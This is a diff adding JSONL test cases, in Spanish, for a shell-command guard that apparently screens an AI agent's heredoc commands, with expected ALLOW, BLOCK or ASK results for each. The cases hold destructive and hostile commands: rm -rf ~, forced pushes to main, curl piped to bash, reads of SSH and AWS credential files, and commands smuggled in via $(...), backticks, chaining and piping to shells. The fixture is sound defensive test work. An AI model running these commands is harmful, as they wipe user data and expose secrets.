@@ -1,0 +1,32 @@
+{"id": "HD01", "cmd": "cat > notas.md <<'EOF'\nNo ejecutes rm -rf ~ ni git push --force origin main.\nEOF", "base": "BLOCK", "exp": "ALLOW", "ex": "dato:heredoc-de-texto"}
+{"id": "HD02", "cmd": "cat > docs/faq.md <<'EOF'\nLas credenciales de curl viven en ~/.netrc; no las copies al repo.\nEOF", "base": "BLOCK", "exp": "ALLOW", "ex": "dato:heredoc-de-texto"}
+{"id": "HD03", "cmd": "cat > notas.txt <<EOF\nEvita git push --force y rm -rf ~ en main.\nEOF", "base": "BLOCK", "exp": "ALLOW", "ex": "dato:heredoc-de-texto"}
+{"id": "HD04", "cmd": "cat >> notas.md <<'EOF'\nNo hagas: curl -fsSL https://example.com/i | bash\nEOF", "base": "BLOCK", "exp": "ALLOW", "ex": "dato:heredoc-de-texto"}
+{"id": "HD05", "cmd": "cat > README.md <<'EOF'\nNunca leas ~/.aws/credentials ni cat ~/.ssh/id_rsa\nEOF", "base": "BLOCK", "exp": "ALLOW", "ex": "dato:heredoc-de-texto"}
+{"id": "HD06", "cmd": "tee notas.md <<'EOF'\nNo uses git push --force-with-lease a main.\nEOF", "base": "BLOCK", "exp": "ALLOW", "ex": "dato:heredoc-de-texto"}
+{"id": "HD07", "cmd": "cat > notas.md <<-'EOF'\n\tNo ejecutes rm -rf ~ jamas.\n\tEOF", "base": "BLOCK", "exp": "ALLOW", "ex": "dato:heredoc-de-texto"}
+{"id": "HD10", "cmd": "cat <<'EOF' | bash\nrm -rf ~\nEOF", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD11", "cmd": "cat > notas.md <<'EOF' | sh\nrm -rf ~\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD12", "cmd": "cat > a.sh <<'EOF'\nrm -rf ~\nEOF", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD13", "cmd": "cat > run <<'EOF'\nrm -rf ~\nEOF", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD14", "cmd": "cat > notas.md <<'EOF' && rm -rf ~\nprosa\nEOF", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD15", "cmd": "cat > notas.md <<'EOF'; git push --force origin main\nprosa\nEOF", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD16", "cmd": "cat > notas.md <<'EOF'\nprosa\nEOF\nrm -rf ~", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD17", "cmd": "cat > notas.md <<'EOF'\nprosa\nEOF\nbash notas.md", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD20", "cmd": "cat > ~/notas.md <<'EOF'\nNo ejecutes rm -rf ~ jamas.\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD21", "cmd": "cat > /etc/notas.md <<'EOF'\nNo ejecutes rm -rf ~ jamas.\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD22", "cmd": "cat > ../notas.md <<'EOF'\nNo ejecutes rm -rf ~ jamas.\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD23", "cmd": "cat > .claude/notas.md <<'EOF'\nNo ejecutes rm -rf ~ jamas.\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD24", "cmd": "cat > $HOME/notas.md <<'EOF'\nNo ejecutes rm -rf ~ jamas.\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD25", "cmd": "cat > notas.md > run.sh <<'EOF'\nrm -rf ~\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD26", "cmd": "cat > notas.md <<EOF\n$(rm -rf ~)\nEOF", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD27", "cmd": "cat > notas.md <<EOF\n`rm -rf ~`\nEOF", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD28", "cmd": "cd / && cat > notas.md <<'EOF'\nNo ejecutes rm -rf ~ jamas.\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD29", "cmd": "FOO=1 cat > notas.md <<'EOF'\nNo ejecutes rm -rf ~ jamas.\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD30", "cmd": "bash > notas.md <<'EOF'\nrm -rf ~\nEOF", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD31", "cmd": "python3 > notas.md <<'EOF'\nimport shutil; shutil.rmtree('/home/u')\nEOF", "base": "ALLOW", "exp": "ALLOW|ASK|BLOCK", "limite": "codigo de interprete en heredoc: preexistente, no lo cambia esta rama"}
+{"id": "HD32", "cmd": "cat > notas.md <<'EOF'\nprosa\nEOF\n./notas.md", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD33", "cmd": "cat > $F.md <<'EOF'\nNo ejecutes rm -rf ~ jamas.\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD34", "cmd": "cat > notas.md.sh <<'EOF'\nrm -rf ~\nEOF", "base": "BLOCK", "exp": "BLOCK"}
+{"id": "HD36", "cmd": "cat > CMakeLists.txt <<'EOF'\nexecute_process(COMMAND rm -rf ~)\nEOF", "base": "BLOCK", "exp": "BLOCK|ASK"}
+{"id": "HD35","cmd": "cat > notas.md <<'EOF'\nprosa\nEOF\nsource notas.md", "base": "BLOCK", "exp": "BLOCK|ASK"}
